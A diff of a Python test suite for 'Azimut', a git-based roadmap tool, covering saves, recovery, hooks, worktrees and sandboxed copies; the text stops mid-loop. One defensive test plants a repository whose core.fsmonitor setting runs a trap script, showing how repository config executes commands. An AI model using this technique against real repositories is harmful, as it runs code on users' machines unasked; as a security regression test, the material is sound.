@@ -11,6 +11,7 @@ import subprocess
 import sys
 import tempfile
 import textwrap
+import time
 import tomllib
 import unicodedata
 from pathlib import Path
@@ -204,6 +205,42 @@ def check_foreign_hook(repo: Repo) -> None:
     hook.unlink()
     repo.git("config", "core.hooksPath", "elsewhere")
     assert install_hook(repo.root, speak("en")) == 1
+    repo.git("config", "--unset", "core.hooksPath")
+    (hook.parent / "commit-msg").unlink(missing_ok=True)
+
+    # a pre-push that reads its input, as git lfs does: kept, and told what to add
+    script, push = Path(__file__).parent, hook.with_name("pre-push")
+    theirs = "#!/bin/sh\n", "cat > .git/read\n"
+    push.write_text("".join(theirs))
+    push.chmod(0o755)
+    (repo.root / "roadmap.toml").write_text(ROADMAP)
+    done = ask(script, repo.root, "--hook")
+    assert done.returncode == 1 and str(push) in done.stderr, done
+    assert push.read_text() == "".join(theirs) and hook.exists()
+    told = ask(script, repo.root, "--check").stderr
+    assert "outdated (pre-push)" in told, told
+    push.write_text(done.stderr.split(":\n", 1)[1].rstrip("\n").join((theirs[0], "\n" + theirs[1])))
+    assert ask(script, repo.root, "--hook").returncode == 0
+    assert "hook" not in ask(script, repo.root, "--check").stderr
+    copy = push.with_name("azimut-pre-push")
+    remote = repo.root / ".git" / "remote"
+    repo.git("init", "-q", "--bare", str(remote))
+    repo.git("add", "-f", "roadmap.toml")
+    repo.commit("chore: start")
+    ignore_roadmap(repo)
+    repo.git("rm", "-q", "--cached", "roadmap.toml")
+    repo.commit("chore: the roadmap stays here")
+    assert not repo.git("push", str(remote), "main"), "ours is called"
+    assert not (repo.root / ".git" / "read").exists()
+    assert repo.git("push", "--no-verify", str(remote), "main")
+    repo.commit("chore: more")
+    assert repo.git("push", str(remote), "main")
+    assert (repo.root / ".git" / "read").read_text().startswith("refs/heads/main ")
+    copy.write_text("# azimut: an older one")
+    assert "outdated (pre-push)" in ask(script, repo.root, "--check").stderr
+    copy.unlink()  # another clone, where Azimut is not
+    repo.commit("chore: again")
+    assert repo.git("push", str(remote), "main")
 
 
 def check_all(repo: Repo) -> None:
@@ -527,8 +564,7 @@ def check_progress_unmerged(repo: Repo) -> None:
     (repo.root / "roadmap.toml").write_text(
         ROADMAP.split('[[feature]]\nid = "couleurs')[0]
     )
-    repo.git("add", ".")
-    repo.commit("chore: start")
+    ignore_roadmap(repo)
     repo.git("checkout", "-b", "dev")
     repo.git("checkout", "-b", "feature/agenda")
     repo.commit("feat(agenda): month view")
@@ -843,15 +879,19 @@ BEFORE_THE_RULE = {
 def check_older_projects(_: Repo) -> None:
     """Each feature of Azimut itself says what it asks of the projects older than it."""
     folder = Path(__file__).parent
-    roadmap = tomllib.loads((folder / "../../roadmap.toml").read_text(encoding="utf-8"))
     shipped = tomllib.loads((folder / "choices.toml").read_text(encoding="utf-8"))
-    status = {feature["id"]: feature["status"] for feature in roadmap["feature"]}
     asking = {choice["feature"] for choice in shipped["choice"]}
     silent = set(shipped["asks_nothing"])
-    unknown = (asking | silent) - set(status)
-    assert not unknown, f"choices.toml: no such feature in roadmap.toml, {unknown}"
     both = asking & silent
     assert not both, f"choices.toml: in asks_nothing, yet it has a choice, {both}"
+    file = azimut.roadmap_folder(folder.parents[1]) / "roadmap.toml"
+    if not file.exists():
+        print("no roadmap here, a clone has none: its features are not compared with choices.toml")
+        return
+    roadmap = tomllib.loads(file.read_text(encoding="utf-8"))
+    status = {feature["id"]: feature["status"] for feature in roadmap["feature"]}
+    unknown = (asking | silent) - set(status)
+    assert not unknown, f"choices.toml: no such feature in roadmap.toml, {unknown}"
     todo = (
         "say in skills/azimut/choices.toml what it asks of older projects: a [[choice]]"
         ' with this "feature", or its id in asks_nothing'
@@ -1864,7 +1904,7 @@ def check_agy(repo: Repo) -> None:
         "here = pathlib.Path.cwd()\n"
         "added = pathlib.Path(sys.argv[sys.argv.index('--add-dir') + 1])\n"
         "assert '\\n+two\\n' in (added / 'changes.diff').read_text()\n"
-        "assert (added / 'sheet_on_dev.md').read_text() == 'on dev\\n'\n"
+        "assert (added / 'sheet_at_start.md').read_text() == 'on dev\\n'\n"
         "seen = sorted(str(p.relative_to(here)) for p in here.rglob('*'))\n"
         "note = [sys.argv[1:], sys.stdin.read(), seen, sorted(os.environ)]\n"
         "(here.parent / 'noted').write_text(json.dumps(note))\n"
@@ -1896,7 +1936,8 @@ def check_agy(repo: Repo) -> None:
     left_out = (work / "given/left_out.diff").read_text()
     assert re.findall(r"^\+\+\+ b/(.*)$", left_out, re.M) == [".agents/hooks.json", "sub/_agents/hooks.json"], left_out
     assert left_out.count("\n+seen()\n") == 2, "a null character does not hide the rest"
-    assert (work / "given/sheet_on_dev.md").read_text() == "on dev\n"
+    # a project that still commits its roadmap: what dev has is what was decided
+    assert (work / "given/sheet_at_start.md").read_text() == "on dev\n"
     # a pass that changes nothing is an answer, not a failure
     assert run(bring, str(work)).returncode == 0 and not (work / "patch").read_text()
     # without its brief, it would improve with no limit named
@@ -2071,7 +2112,7 @@ def check_copy(repo: Repo) -> None:
         assert (copy / name).read_bytes() == content, name
     changes = (work / "given/changes.diff").read_bytes()
     assert b"feat(a): late" in changes and b"\n+two\n" in changes and b"\x1b" not in changes, changes
-    assert not (work / "given/sheet_on_dev.md").read_bytes(), "there is no sheet on dev"
+    assert not (work / "given/sheet_at_start.md").read_bytes(), "there is no sheet on dev"
     left_out = (work / "given/left_out.diff").read_text()
     assert set(re.findall(r"^\+\+\+ b/(.*)$", left_out, re.M)) == {
         ".AGENTS/hooks.json", ".gemini/hooks.json", "deep/.agent", "deep/_agents", "deep/er/_Agent/hooks.json"
@@ -2736,12 +2777,18 @@ def check_improve(repo: Repo) -> None:
     """The critic of a delivered feature works in a copy: the project stays as it was."""
     folder = Path(__file__).parent
     text = (folder / "SKILL.md").read_text(encoding="utf-8")
-    (command,) = re.findall(r"`(copy=\$\(mktemp -d\).*?)`", text)
+    (critic,) = re.findall(r"^2\. \*\*Critic\*\*(?:.*\n)*?(?=3\. )", text, re.M)
+    told = re.findall(r"`azimut\.py (.*?)`", critic)
+    assert told == ['--save "critique <id>"', "--clone", "--since <save>"], told
     project, made = repo.root / "a project", repo.root / "made"
     project.mkdir()
     made.mkdir()
     own = Repo(str(project))
-    (project / ".gitignore").write_text(".env\n")
+    (project / ".gitignore").write_text(".env\n/roadmap.toml\n/roadmap/\n/azimut.toml\n")
+    (project / "roadmap").mkdir()
+    (project / "roadmap.toml").write_text('[[feature]]\nid = "app"\n')
+    sheet = project / "roadmap/app.md"
+    sheet.write_text("delivered\n")
     own.git("add", ".")
     own.commit("chore: start")
     own.git("checkout", "-b", "dev")
@@ -2763,15 +2810,17 @@ def check_improve(repo: Repo) -> None:
         files = (file for file in project.rglob("*") if file.is_file())
         return {str(file): file.read_bytes() for file in files}
 
+    os.environ["TMPDIR"] = str(made)
+    save = ask(folder, project, "--save", "critique app").stdout.strip()
     before = state()
-    shown = subprocess.run(
-        ["bash", "-c", command], check=True, cwd=project,
-        capture_output=True, text=True, env=os.environ | {"TMPDIR": str(made)},
-    )  # fmt: skip
+    shown = ask(folder, project, "--clone")
     copy = Path(shown.stdout.strip())
     assert made in copy.parents, shown
     assert (copy / "app.py").read_text() == "delivered\n", "the copy is what dev has"
     assert not (copy / ".env").exists(), "no secret goes to the critic"
+    # git ignores the roadmap: the clone alone would not have it
+    assert (copy / "roadmap/app.md").read_text() == "delivered\n"
+    assert (copy / "roadmap.toml").exists() and not (copy / "azimut.toml").exists()
     # git shares the files of a local clone unless told not to: writing in one changes both
     objects = [file for file in (copy / ".git/objects").rglob("*") if file.is_file()]
     assert objects and all(file.stat().st_nlink == 1 for file in objects)
@@ -2782,15 +2831,18 @@ def check_improve(repo: Repo) -> None:
     assert not theirs.git("cat-file", "-e", draft), "only the history of dev"
     assert theirs.commit("feat(app): by the critic")
     assert not theirs.git("push", "origin", "HEAD:refs/heads/critic")
+    (copy / "roadmap/app.md").write_text("by the critic\n")
     assert state() == before
+    # a sheet of the project changed by mistake: git status would not say it
+    assert not ask(folder, project, "--since", save).stdout
+    sheet.write_text("by mistake\n")
+    assert "+by mistake\n" in ask(folder, project, "--since", save).stdout
     # no dev to copy: no path is given, so no critic is launched on an empty folder
     own.git("checkout", "main")
     own.git("branch", "-D", "dev")
     before, copies = state(), set(made.iterdir())
-    shown = subprocess.run(
-        ["bash", "-c", command], check=False, cwd=project,
-        capture_output=True, text=True, env=os.environ | {"TMPDIR": str(made)},
-    )  # fmt: skip
+    shown = ask(folder, project, "--clone")
+    del os.environ["TMPDIR"]
     assert shown.returncode and not shown.stdout, shown
     assert set(made.iterdir()) == copies, "a copy that failed leaves nothing behind"
     assert state() == before
@@ -2806,12 +2858,11 @@ def check_improve_rounds(repo: Repo) -> None:
     line = "## Reviews\n- 2026-12-01, session: PASS\n- critique {}, sonnet medium: 2 points, {} kept\n"  # fmt: skip
 
     def after(status: str, text: str) -> str:
-        """Write what the round leaves on dev, then return the next command."""
+        """Write what the round leaves, then return the next command."""
         (repo.root / "roadmap.toml").write_text(
             f'[[feature]]\nid = "notes"\ntitle = "Notes"\n{status}\ngoal = "Notes."\n'
         )
         sheet.write_text(text)
-        assert repo.git("add", ".") and repo.commit("docs(roadmap): improve notes")
         run = [sys.executable, str(script), str(repo.root)]
         checked = subprocess.run([*run, "--check"], check=False, capture_output=True, text=True)  # fmt: skip
         said = checked.stdout + checked.stderr
@@ -3011,6 +3062,1196 @@ def check_instructions(repo: Repo) -> None:
     assert "?? AGENTS.md" in git("status", "--porcelain")
 
 
+def ignore_roadmap(repo: Repo) -> None:
+    """Commit once what keeps the roadmap out of git."""
+    (repo.root / ".gitignore").write_text("/roadmap.toml\n/roadmap/\n/azimut.toml\n")
+    repo.git("add", ".gitignore")
+    repo.commit("chore: keep the roadmap out of git")
+
+
+def list_saves(repo: Repo) -> list[str]:
+    """Return the messages of the history of the roadmap, the last one first."""
+    store = repo.root / ".git" / "azimut"
+    call = ["git", "-C", str(store), "log", "--format=%s"]
+    return subprocess.run(
+        call, check=True, capture_output=True, text=True
+    ).stdout.splitlines()
+
+
+def check_history(repo: Repo) -> None:
+    """The roadmap git ignores has its own history, and survives the checkout of an old one."""
+    script, root, saves = Path(__file__).parent, repo.root, repo.root / ".git" / "azimut"
+    roadmap, sheet, late = (
+        root / name for name in ("roadmap.toml", "roadmap/agenda.md", "roadmap/late.md")
+    )
+    sheet.parent.mkdir()
+    roadmap.write_text(ROADMAP)
+    sheet.write_text("old\n")
+    # neither an attribute of the project nor a setting of the user changes or stops a save
+    (root / ".gitattributes").write_text("*.md text eol=lf ident\n")
+    repo.git("add", ".")
+    repo.commit("docs(roadmap): start")
+    repo.git("tag", "v1")
+    repo.git("checkout", "-b", "dev")
+
+    # still committed: read as before, nothing is written
+    done = ask(script, root, "--list")
+    assert done.returncode == 0 and not done.stderr and not saves.exists(), done
+    done = ask(script, root, "--save", "x")
+    assert done.returncode == 1 and "not saved" in done.stderr and not saves.exists()
+
+    repo.git("rm", "-rq", "--cached", "roadmap.toml", "roadmap")
+    assert ask(script, root, "--save", "x").returncode == 1, "HEAD still holds it"
+    ignore_roadmap(repo)
+    new = b"new $Id$\r\n"
+    sheet.write_bytes(new)
+    late.write_text("late\n")
+    (root / "azimut.toml").write_text("autopilot = false\n")
+    # looking writes nothing: --all and Paseo
+    os.environ["XDG_CACHE_HOME"] = str(root / ".git" / "cache")
+    ask(script, root, "--json")
+    ask(script, root, "--stdout")
+    ask(script, root, "--json", "--folders", str(root))
+    ask(script, root, "--all", "--no-open")
+    assert not saves.exists()
+
+    hooks = root / ".git" / "gitconfig"
+    hooks.write_text("[commit]\n\tgpgSign = true\n[gpg]\n\tprogram = false\n")
+    os.environ["GIT_CONFIG_GLOBAL"] = str(hooks)
+    done = ask(script, root, "--list")
+    del os.environ["GIT_CONFIG_GLOBAL"]
+    assert done.returncode == 0 and not done.stderr, done
+    assert list_saves(repo) == ["azimut.py"]
+    ask(script, root, "--list")
+    assert len(list_saves(repo)) == 1, "nothing changed"
+    done = ask(script, root, "--save", "docs(agenda): relay 1 starts")
+    assert done.returncode == 0 and re.fullmatch(r"[0-9a-f]+\n", done.stdout), done
+    assert list_saves(repo)[0] == "docs(agenda): relay 1 starts", "a point, even unchanged"
+    assert ask(script, root, "--save", " ").returncode == 2
+
+    # seen neither by git status nor by a clone
+    call = ["git", "-C", str(root), "status", "--porcelain"]
+    assert not subprocess.run(call, check=True, capture_output=True).stdout
+    clone = root / ".git" / "clone"
+    assert repo.git("clone", "-q", str(root), str(clone))
+    assert not (clone / "roadmap.toml").exists()
+    assert not (clone / ".git" / "azimut").exists()
+
+    # an old commit overwrites it and takes it away: never saved, then put back
+    count = len(list_saves(repo))
+    assert repo.git("checkout", "v1") and sheet.read_text() == "old\n"
+    done = ask(script, root, "--list")
+    assert done.returncode == 0 and "not saved" in done.stderr, done
+    assert len(list_saves(repo)) == count
+    assert repo.git("checkout", "dev") and not roadmap.exists()
+    for looking in ("--json", "--stdout"):
+        done = ask(script, root, looking)
+        assert done.returncode == 1 and "--check puts it back" in done.stderr, done
+    assert not roadmap.exists()
+    late.write_text("written since\n")
+    done = ask(script, root, "--list")
+    assert done.returncode == 0 and "put back" in done.stderr, done
+    assert roadmap.read_text() == ROADMAP and sheet.read_bytes() == new
+    assert late.read_text() == "written since\n", "what is there is never overwritten"
+
+    # in the index, as an old branch being merged brings them: maybe not the user's
+    count = len(list_saves(repo))
+    repo.git("add", "-f", "roadmap")
+    ask(script, root, "--list")
+    assert len(list_saves(repo)) == count
+    repo.git("reset", "-q")
+
+    # a sheet deleted alone is a wish, still in the history
+    late.unlink()
+    done = ask(script, root, "--list")
+    assert "No longer in the roadmap: roadmap/" in done.stderr and "put back" not in done.stderr, done
+    assert not ask(script, root, "--list").stderr and not late.exists()
+    assert len(list_saves(repo)) == count + 1
+    call = ["git", "-C", str(saves), "show", "HEAD~1:roadmap/late.md"]
+    shown = subprocess.run(call, check=True, capture_output=True, text=True).stdout
+    assert shown == "written since\n"
+
+    # another session is saving: left alone, said, and the next call saves
+    sheet.write_text("newer\n")
+    lock = saves / "index.lock"
+    lock.touch()
+    done = ask(script, root, "--list")
+    assert done.returncode == 0 and "will try again" in done.stderr, done
+    assert ask(script, root, "--save", "x").returncode == 1
+    lock.unlink()
+    assert not ask(script, root, "--list").stderr
+    assert len(list_saves(repo)) == count + 2
+
+    # a session puts it back too, and tells the user
+    roadmap.unlink()
+    told = json.loads(ask(script, root, "--session").stdout)
+    assert "put back" in told["systemMessage"] and roadmap.exists(), told
+    assert "put back" in told["hookSpecificOutput"]["additionalContext"]
+    sheet.write_text("in a session\n")
+    assert "put back" not in ask(script, root, "--session", "compact").stdout
+    assert len(list_saves(repo)) == count + 4  # one more for what was put back
+
+
+def check_recovery(repo: Repo) -> None:
+    """Recovery writes only missing, ignored files, in another clone too."""
+    root, script = repo.root, Path(__file__).parent
+    index, own, sheets = (root / name for name in ("roadmap.toml", "azimut.toml", "roadmap"))
+    sheets.mkdir()
+    index.write_text(ROADMAP)
+    own.write_text("autopilot = true\n")
+    (sheets / "a.md").write_text("old\n")
+    (sheets / "[a].md").write_text("brackets\n")
+    assert repo.git("add", ".") and repo.commit("chore: before conversion")
+    assert repo.git("rm", "-rq", "--cached", "--", *azimut.ROADMAP)
+    ignore_roadmap(repo)
+    # A pull deleted the tracked files. A newer sheet and settings already exist.
+    index.unlink()
+    (sheets / "[a].md").unlink()
+    (sheets / "a.md").write_text("new\n")
+    own.write_text("autopilot = false\n")
+    done = ask(script, root, "--list")
+    assert done.returncode == 2 and "comes back with: git -C" in done.stderr, done
+    subprocess.run(shlex.split(done.stderr.split("comes back with: ")[1]), check=True)
+    assert index.read_text() == ROADMAP and (sheets / "[a].md").read_text() == "brackets\n"
+    assert own.read_text() == "autopilot = false\n" and (sheets / "a.md").read_text() == "new\n"
+
+    assert ask(script, root, "--save", "local").returncode == 0
+    index.unlink()
+    own.unlink()
+    shutil.rmtree(sheets)
+    ignore = root / ".gitignore"
+    rules = ignore.read_text()
+    for line in ("/roadmap/", "/azimut.toml"):
+        ignore.write_text(rules.replace(line, ""))
+        done = ask(script, root, "--list")
+        assert done.returncode and "not saved" in done.stderr, done
+        assert "--check puts it back" not in done.stderr, done
+        session = json.loads(ask(script, root, "--session").stdout)
+        assert "not saved" in session["systemMessage"], session
+        assert not any(path.exists() for path in (index, sheets, own))
+    ignore.write_text(rules)
+    assert ask(script, root, "--list").returncode == 0
+    assert own.read_text() == "autopilot = false\n" and (sheets / "a.md").read_text() == "new\n"
+
+
+def check_history_worktrees(repo: Repo) -> None:
+    """All the worktrees use the roadmap of the main folder, each with its own branch."""
+    script, root = Path(__file__).parent, repo.root
+    ignore_roadmap(repo)
+    repo.git("checkout", "-b", "dev")
+    tree = root / ".git" / "elsewhere"
+    assert repo.git("worktree", "add", "-b", "feature/two", str(tree))
+    done = ask(script, tree, "--list")
+    assert done.returncode == 2 and "No roadmap.toml" in done.stderr, done
+    both = [str(root), str(tree)]
+    shown = json.loads(ask(script, root, "--json", "--folders", *both).stdout)
+    assert shown == dict.fromkeys(both), shown
+
+    (root / "roadmap").mkdir()
+    (root / "roadmap.toml").write_text(
+        "".join(
+            f'[[feature]]\nid = "{name}"\ntitle = "{name}"\nstatus = "active"\n'
+            for name in ("one", "two")
+        )
+    )
+    for name in ("one", "two"):
+        (root / "roadmap" / f"{name}.md").write_text("## Steps\n- [ ] a\n")
+    (root / "azimut.toml").write_text("autopilot = true\n")
+    shown = json.loads(ask(script, root, "--json", "--folders", *both).stdout)
+    assert [told["title"] for told in shown.values()] == ["one", "two"], shown
+    told = json.loads(ask(script, tree, "--json").stdout)
+    assert told["branch"] == "feature/two" and told["autopilot"] == "project", told
+    told = json.loads(ask(script, tree, "--session").stdout)
+    assert str(root / "azimut.toml") in told["hookSpecificOutput"]["additionalContext"]
+    assert len(list_saves(repo)) == 1 and not (tree / "roadmap.toml").exists()
+    copy = ask(script, tree, "--copy", "two")
+    assert copy.returncode == 0, copy
+    copied = Path(copy.stdout.strip(), "copy/roadmap/two.md")
+    assert copied.read_text() == "## Steps\n- [ ] a\n", "the one of the main folder"
+    shutil.rmtree(copy.stdout.strip())
+
+    # erased in the main folder: put back from a worktree
+    (root / "roadmap.toml").unlink()
+    assert ask(script, tree, "--list").stdout.count("active") == 2
+    assert (root / "roadmap.toml").exists() and not (tree / "roadmap.toml").exists()
+
+    # never committed: the work made directly on dev counts since the first save
+    os.environ["GIT_COMMITTER_DATE"] = "2001-01-01T00:00:00Z"
+    repo.commit("feat(one): before")
+    del os.environ["GIT_COMMITTER_DATE"]
+    assert "directly" not in ask(script, root, "--check").stderr
+    repo.commit("feat(one): after")
+    done = ask(script, root, "--check").stderr
+    assert "after" in done and "before" not in done, done
+
+
+def check_start_local(repo: Repo) -> None:
+    """The sheet of a start is found again, and goes with the roadmap to who works on a copy."""
+    script, root = Path(__file__).parent, repo.root
+    os.environ["XDG_CACHE_HOME"] = str(root / ".git" / "cache")
+    (root / "azimut.toml").write_text("# old settings\n")
+    assert repo.git("add", "azimut.toml") and repo.commit("chore: before conversion")
+    old = azimut.git(root, "rev-parse", "HEAD").strip()
+    assert repo.git("rm", "--cached", "azimut.toml")
+    ignore_roadmap(repo)
+    repo.git("checkout", "-b", "dev")
+    sheet, own = root / "roadmap/a.md", root / "azimut.toml"
+    sheet.parent.mkdir()
+    (root / "roadmap.toml").write_text('[[feature]]\nid = "a"\ntitle = "A"\n')
+    own.write_text("autopilot = false\n")
+    decided = b"## Decisions\r\n- with the user \xc3\xa9\n"
+    sheet.write_text("first time\n")
+    ask(script, root, "--save", "start a")
+    sheet.write_bytes(decided)
+    ask(script, root, "--save", "start a")
+    repo.git("checkout", "-b", "feature/a")
+    sheet.write_bytes(decided + b"- by a model\n")
+    ask(script, root, "--save", "start ab")
+
+    def shown(*args: str) -> tuple[int, bytes]:
+        call = [sys.executable, "-B", str(script / "azimut.py"), str(root), *args]
+        done = subprocess.run(call, check=False, capture_output=True)
+        return done.returncode, done.stdout
+
+    assert shown("--at-start", "a") == (0, decided), "the last start, byte for byte"
+    # never started, or saved without a sheet: nothing passes for what was decided
+    assert shown("--at-start", "b") == shown("--at-start", "ab") == (1, b"")
+
+    def copied() -> Path:
+        done = ask(script, root, "--copy", "a")
+        assert done.returncode == 0 and not done.stderr, done
+        return Path(done.stdout.strip())
+
+    work = copied()
+    assert (work / "given/sheet_at_start.md").read_bytes() == decided
+    for name in ("roadmap.toml", "roadmap/a.md", "azimut.toml"):
+        assert (work / "copy" / name).read_bytes() == (root / name).read_bytes(), name
+    # it never comes back, even when the copy no longer ignores it
+    (work / "copy/roadmap/a.md").write_text("by the tool\n")
+    (work / "copy/roadmap/new.md").write_text("by the tool\n")
+    (work / "copy/.gitignore").write_text("")
+    assert ask(script, root, "--patch", str(work)).returncode == 0
+    patch = (work / "patch").read_text()
+    assert "a/.gitignore" in patch and "by the tool" not in patch and "autopilot" not in patch, patch
+    # The tool can also replace base with a real commit that tracked the settings.
+    (work / "base").write_text(old)
+    (work / "copy/code.txt").write_text("wanted\n")
+    assert ask(script, root, "--patch", str(work)).returncode == 0
+    patch = (work / "patch").read_text()
+    assert "+wanted" in patch and "azimut.toml" not in patch and "autopilot" not in patch, patch
+    # a link would lead the tool out of its copy
+    private = root / ".git/azimut_private"
+    private.write_text("private\n")
+    (root / "roadmap/link.md").symlink_to(private)
+    done = ask(script, root, "--copy", "a")
+    assert done.returncode and "roadmap/link.md, a link" in done.stderr, done
+    done = ask(script, root, "--clone")
+    assert done.returncode and not done.stdout and "roadmap/link.md is a link" in done.stderr, done
+    (root / "roadmap/link.md").unlink()
+    own.unlink()
+    own.symlink_to(private)
+    done = ask(script, root, "--clone")
+    assert done.returncode and not done.stdout and "azimut.toml is a link" in done.stderr, done
+
+
+def check_method_local(repo: Repo) -> None:
+    """The method never commits the roadmap, and a feature goes to its delivery as it says."""
+    script, root, skills = Path(__file__).parent, repo.root, Path(__file__).parents[1]
+    files = [*skills.glob("*/*.md"), *skills.parent.glob("agents/*.md")]
+    texts = {file: file.read_text(encoding="utf-8") for file in files}
+    known = subprocess.run([sys.executable, str(script / "azimut.py"), "--help"], check=True, capture_output=True, text=True).stdout  # fmt: skip
+    for file, text in texts.items():
+        # neither a commit of it, nor a branch that would hold another one
+        wrong = re.findall(r"docs\([^`]*|git (?:show|checkout|add|commit) [^`]*(?:roadmap|azimut\.toml)[^`]*", text)  # fmt: skip
+        assert not wrong, f"{file}: {wrong}"
+        for option in re.findall(r"azimut\.py[^`\n]*? (--[a-z-]+)", text):
+            assert option in known, f"{file}: {option}"
+
+    # as a new project is made: everything is added, the roadmap stays out
+    (lines,) = re.findall(r"```\n(/roadmap.*?)```", texts[skills / "new/SKILL.md"], re.S)
+    (root / ".gitignore").write_text(lines)
+    (root / "roadmap").mkdir()
+    (root / "AGENTS.md").write_text("Method: Azimut, see /azimut\n")
+    (root / "azimut.toml").write_text("autopilot = false\n")
+    sheet, index = root / "roadmap/a.md", root / "roadmap.toml"
+
+    def status(value: str) -> None:
+        index.write_text(f'[[feature]]\nid = "a"\ntitle = "A"\nstatus = {value}\n')
+
+    def save(message: str) -> str:
+        """Save with a message that the texts give, for the feature a."""
+        assert any(f'--save "{message}"' in text for text in texts.values()), message
+        filled = message.replace("<id>", "a").replace("<n>", "2")
+        done = ask(script, root, "--save", filled)
+        assert done.returncode == 0 and not done.stderr, done
+        return done.stdout.strip()
+
+    status('"planned"')
+    sheet.write_text("## Decisions\n- by the user\n\n## Steps\n- [ ] one\n")
+    assert repo.git("add", ".") and repo.commit("chore: start") and repo.git("checkout", "-b", "dev")
+    assert ask(script, root, "--hook").returncode == 0
+    save("new project")
+    # what tells a project not converted is not said of this one
+    assert repo.git("check-ignore", "roadmap.toml")
+
+    assert repo.git("checkout", "-b", "feature/a")
+    status('"active"')
+    save("start <id>")
+    decided = sheet.read_text()
+    before = save("<id>: before step <n>")
+    assert repo.commit("feat(a): one")
+    sheet.write_text(decided.replace("[ ]", "[x]").replace("user\n", "user\n- by the builder\n"))
+    seen = ask(script, root, "--since", before).stdout
+    assert "+- by the builder" in seen and "+- [x] one" in seen, seen
+    before, built = save("<id>: before relay <n>"), sheet.read_text()
+    sheet.write_text("by the improver\n")
+    assert ask(script, root, "--put-back", before, "roadmap/a.md").returncode == 0
+    assert sheet.read_text() == built and ask(script, root, "--at-start", "a").stdout == decided
+
+    # parked, then taken up again: nothing goes from a branch to another
+    sheet.write_text(f"{built}\n## To decide\n- Which?\n")
+    save("park <id>")
+    assert repo.git("checkout", "dev")
+    assert "Nothing left" in ask(script, root, "--next").stdout
+    sheet.write_text(built.replace("## Steps", "- this one (answered by the user)\n\n## Steps"))
+    assert ask(script, root, "--next").stdout.strip() == "/azimut deliver a"
+    assert repo.git("merge", "--no-ff", "--no-edit", "feature/a")
+    assert ask(script, root, "--next").stdout.strip() == "/azimut deliver a", "stopped halfway"
+    status('"done"\ndelivered = 2026-12-27')
+    save("deliver <id>")
+    assert repo.git("branch", "-d", "feature/a")
+    done = ask(script, root, "--check")
+    assert done.returncode == 0 and not done.stderr, done
+    # Before leaving for an old tag, the documented command must give a
+    # recovery point containing even the most recent, unsaved edits.
+    sheet.write_text("last edit before leaving\n")
+    point = save("before checkout")
+    assert azimut.git_saves(root, "show", f"{point}:roadmap/a.md") == sheet.read_text()
+    said = subprocess.check_output(["git", "log", "--all", "--name-only", "--format="], cwd=root, text=True)
+    assert set(said.split()) == {".gitignore", "AGENTS.md"}, said
+    assert not subprocess.check_output(["git", "status", "--porcelain"], cwd=root)
+
+
+def check_snapshot(repo: Repo) -> None:
+    """What a tool changed in the roadmap is seen and put back, never deleted with the rest."""
+    script, root = Path(__file__).parent, repo.root
+    ignore_roadmap(repo)
+    sheets, own = root / "roadmap", root / "azimut.toml"
+    sheets.mkdir()
+    (root / "roadmap.toml").write_text('[[feature]]\nid = "a"\n')
+    own.write_text("autopilot = false\n")
+    for name in ("a", "b", "gone"):
+        (sheets / f"{name}.md").write_text(f"{name}\n")
+    (sheets / "a.png").write_bytes(b"\x89PNG\0one")
+    with (root / ".gitignore").open("a") as file:
+        file.write("*.pyc\nsub/\n")
+    (root / "code.pyc").write_text("cache\n")
+    (root / "sub/roadmap").mkdir(parents=True)
+    (root / "sub/roadmap/x").write_text("not the roadmap\n")
+
+    # the commands of the method, as they are written there
+    text = (script / "models.md").read_text(encoding="utf-8")
+    (listed,) = re.findall(r"`(git ls-files -z -o -i .*?) > ", text)
+    seen = subprocess.run(["bash", "-c", listed], check=True, cwd=root, capture_output=True, text=True).stdout
+    assert re.findall(r"  (.*)", seen) == ["code.pyc", "sub/roadmap/x"], seen
+    (saving,) = re.findall(r"`python3 \"<azimut>/azimut.py\" \"<project>\" (--save .*?) > ", text)
+    save = ask(script, root, *shlex.split(saving)).stdout.strip()
+    assert re.fullmatch("[0-9a-f]+", save), save
+    done = ask(script, root, "--since", save)
+    assert done.returncode == 0 and not done.stdout, done
+
+    # the tool rewrites, adds, deletes; meanwhile another session writes a sheet
+    (sheets / "a.md").write_text("planted\n")
+    (sheets / "a.png").write_bytes(b"\x89PNG\0two")
+    (sheets / "new.md").write_text("planted\n")
+    (sheets / "gone.md").unlink()
+    own.write_text("autopilot = true\n")
+    (sheets / "b.md").write_text("by the user\n")
+    ask(script, root, "--list")  # saved by any call: still seen since the save of before
+    done = ask(script, root, "--since", save)
+    names = set(re.findall(r"^diff --git a/(\S+)", done.stdout, re.M))
+    changed = {"roadmap/a.md", "roadmap/a.png", "roadmap/new.md", "roadmap/gone.md", "azimut.toml"}
+    assert done.returncode == 0 and names == changed | {"roadmap/b.md"}, done
+    done = ask(script, root, "--put-back", save, *sorted(changed))
+    assert done.returncode == 0 and not done.stderr, done
+    assert (sheets / "a.md").read_text() == "a\n" and (sheets / "gone.md").read_text() == "gone\n"
+    assert (sheets / "a.png").read_bytes() == b"\x89PNG\0one" and not (sheets / "new.md").exists()
+    assert own.read_text() == "autopilot = false\n"
+    assert (sheets / "b.md").read_text() == "by the user\n", "what was not named stays"
+    # A checkout immediately after --put-back must not bring the tool's edits back.
+    (root / "roadmap.toml").unlink()
+    shutil.rmtree(sheets)
+    restored = ask(script, root, "--list")
+    assert restored.returncode == 0 and "put back" in restored.stderr, restored
+    assert (sheets / "a.md").read_text() == "a\n" and not (sheets / "new.md").exists()
+    assert (sheets / "b.md").read_text() == "by the user\n"
+    # a save after what was put back, one by --put-back, then the one that compared
+    assert azimut.git_saves(root, "show", "HEAD^^:roadmap/a.md") == "planted\n"
+    names = re.findall(r"^diff --git a/(\S+)", ask(script, root, "--since", save).stdout, re.M)
+    assert names == ["roadmap/b.md"], names
+
+    # the folder replaced by a link: what it leads to is neither read nor written
+    outside = root / ".git/outside"
+    sheets.rename(root / ".git/moved")
+    outside.mkdir()
+    (outside / "a.md").write_text("private\n")
+    sheets.symlink_to(outside)
+    assert "private" not in ask(script, root, "--since", save).stdout
+    assert ask(script, root, "--put-back", save, "roadmap").returncode == 0
+    assert not sheets.is_symlink() and (sheets / "a.md").read_text() == "a\n"
+    assert [file.read_text() for file in outside.iterdir()] == ["private\n"]
+
+    # a repository planted there: git would run what its settings say, out of the sandbox
+    ran, trap, planted = root / ".git/ran", root / ".git/trap", sheets / "deep/sub"
+    trap.write_text(f'#!/bin/sh\necho ran >> "{ran}"\n')
+    trap.chmod(0o755)
+    planted.mkdir(parents=True)
+    theirs = Repo(str(planted))
+    theirs.commit("x")
+    theirs.git("config", "core.fsmonitor", str(trap))
+    theirs.git("status")
+    assert ran.exists(), "the trap is not set: this check shows nothing"
+    ran.unlink()
+    for args in (["--list"], ["--save", "x"], ["--since", save]):
